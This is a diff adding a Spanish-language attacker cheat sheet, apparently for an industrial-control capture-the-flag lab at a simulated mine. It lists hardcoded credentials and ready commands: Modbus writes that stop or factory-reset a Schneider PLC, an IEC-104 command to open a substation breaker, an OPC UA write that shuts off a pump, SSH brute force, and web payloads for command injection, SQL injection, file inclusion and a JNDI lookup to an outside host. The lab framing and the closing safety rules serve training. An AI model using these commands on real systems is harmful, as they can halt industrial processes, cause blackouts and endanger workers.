@@ -1,0 +1,139 @@
+================================================================
+  MINA EL DORADO — CHEATSHEET RÁPIDO DEL ATACANTE
+================================================================
+
+INVENTARIO ESPERADO (red OT 172.25.10.0/24):
+  .21  Trituradora    Schneider M340      Modbus/502
+  .22  Banda          Allen-Bradley L73   Modbus/502
+  .23  Bombas         Siemens S7-1214C    S7/102 + Web/80
+  .24  Ventilación    CompactLogix 5380   EtherNet-IP/44818
+  .25  Cargador RTU   SEL-3530 RTAC       DNP3/20000 + Telnet/23
+  .26  BMS Edificios  Honeywell           BACnet/47808 UDP
+  .27  OPC UA Server  Kepware KEPServerEX OPC UA/4840
+  .28  Subestación    ABB RTU560          IEC-104/2404
+  .30  Switch         Hirschmann RSP35    SNMP/161 UDP
+
+INVENTARIO IT (172.25.20.0/24):
+  .10  HMI Web        http://172.25.20.10:8080
+  .40  Eng Workstation SSH/22 FTP/21 HTTP/80 SMB/445 DCOM-RPC/135
+
+INVENTARIO DMZ (172.25.30.0/24):
+  .50  Historian      MariaDB/3306 (sa/Pa55w0rd2019!)
+
+================================================================
+  DESCUBRIMIENTO (no agresivo)
+================================================================
+
+  arp-scan --interface=eth0 172.25.10.0/24
+  nmap -sn -PR 172.25.10.0/24
+  nmap -sn -PA502 172.25.10.0/24
+
+================================================================
+  ESCANEO POR PROTOCOLO
+================================================================
+
+  # Modbus TCP (Trituradora .21, Banda .22)
+  nmap -p502 --script modbus-discover 172.25.10.21
+  mbtget -r3 -a 0 -n 10 172.25.10.21
+  mbtget -w5 -a 0 0 172.25.10.21          # ¡APAGA producción!
+  mbtget -w6 -a 100 57005 172.25.10.21    # 0xDEAD = Stop CPU (CVE-2018-7842)
+
+  # S7comm (Bombas .23)
+  nmap -p102 --script s7-info 172.25.10.23
+  python3 -c "import snap7; c=snap7.client.Client(); c.connect('172.25.10.23',0,1); print(c.get_cpu_info())"
+  # CVE-2017-12741 — Stop CPU vía función 0x29
+
+  # EtherNet/IP (Ventilación .24)
+  nmap -p44818 --script enip-info 172.25.10.24
+
+  # DNP3 (Cargador .25)
+  nmap -p20000 --script dnp3-info 172.25.10.25
+  telnet 172.25.10.25 23                  # sel/TAIL
+  # CVE-2013-2787 — fragmentación: enviar paquete con length inconsistente
+
+  # BACnet (Edificios .26)
+  nmap -sU -p47808 --script bacnet-info 172.25.10.26
+  bacwi                                    # Who-Is broadcast
+
+  # OPC UA (Servidor .27)
+  python3 -c "from asyncua.sync import Client; c=Client('opc.tcp://172.25.10.27:4840/MinaEldorado'); c.connect(); print(c.get_root_node().get_children())"
+  # CVE-2018-8865: anonymous login habilitado
+  # Discovery endpoint expone toda la estructura
+
+  # IEC 60870-5-104 (Subestación .28)
+  nmap -p2404 --script iec-identify 172.25.10.28
+  python3 /opt/iec104-toolkit/iec104.py 172.25.10.28
+
+  # SNMP (Switch .30)
+  onesixtyone -c /opt/wordlists/communities.txt 172.25.10.30
+  snmpwalk -v2c -c public  172.25.10.30
+  snmpwalk -v2c -c public  172.25.10.30 1.3.6.1.4.1.8072.1.3.2.3.1.2  # extends
+
+================================================================
+  PIVOTE IT
+================================================================
+
+  # Engineering WS .40
+  ftp 172.25.20.40                         # anonymous, get historian.ini
+  smbclient -L //172.25.20.40 -N
+  enum4linux -a 172.25.20.40
+  hydra -L users.txt -P pass.txt ssh://172.25.20.40
+  curl 'http://172.25.20.40/?debug=1'      # info disclosure
+  curl 'http://172.25.20.40/?ping=8.8.8.8;id'  # cmd injection
+  curl 'http://172.25.20.40/?id=1%27%20OR%201=1--'  # SQLi
+  curl 'http://172.25.20.40/?page=/etc/passwd'      # LFI
+  curl 'http://172.25.20.40/?log_level=info' -A '${jndi:ldap://x.x.x.x/a}' # log4shell-like
+
+  # Historian .50
+  mysql -h 172.25.30.50 -u sa -pPa55w0rd2019!
+  > USE scada_historian; SHOW TABLES; SELECT * FROM scada_users;
+
+================================================================
+  EXPLOTACIÓN AVANZADA
+================================================================
+
+  # Stuxnet-like (escribir RPM fuera de rango)
+  mbtget -w6 -a 0 1500 172.25.10.21
+
+  # Stop CPU Schneider
+  mbtget -w6 -a 100 57005 172.25.10.21    # 0xDEAD
+
+  # Factory reset Schneider
+  mbtget -w6 -a 200 51966 172.25.10.21    # 0xCAFE
+
+  # IEC-104 — abrir interruptor general (¡blackout!)
+  # Comando C_SC_NA_1, IOA=105, valor=0
+  python3 /opt/iec104-toolkit/iec104.py --send-command 172.25.10.28 105 0
+
+  # OPC UA — escribir variable Bomba_1_Run = false
+  python3 -c "
+from asyncua.sync import Client
+c = Client('opc.tcp://172.25.10.27:4840/MinaEldorado')
+c.connect()
+node = c.nodes.objects.get_child(['2:MinaEldorado', '2:Bombas_Achique', '2:Bomba_1_Run'])
+node.write_value(False)
+"
+
+================================================================
+  CAPTURA DE TRÁFICO (volumen /captures montado)
+================================================================
+
+  tcpdump -i eth0 -w /captures/sesion_$(date +%Y%m%d_%H%M).pcap
+  tshark -i eth0 -Y 'tcp.port==502' -w /captures/modbus.pcap
+
+================================================================
+  NO OLVIDES
+================================================================
+
+  El HMI te ve. http://172.25.20.10:8080 muestra:
+    - Cuántos PPS estás generando
+    - Qué técnicas de escaneo (NULL/FIN/Xmas) detectó
+    - Si causaste downtime (badge ROJO + USD perdidos)
+
+  En un cliente real, sigue las reglas:
+    - Empieza siempre cortés: -T2 --max-rate 50
+    - Nunca -sN/-sF/-sX en OT
+    - Coordina ventana de mantenimiento
+    - Avisa antes de cualquier escritura
+
+  HAY 15 FLAGS escondidos. Empieza por curl http://172.25.20.40/ y mira el HTML.
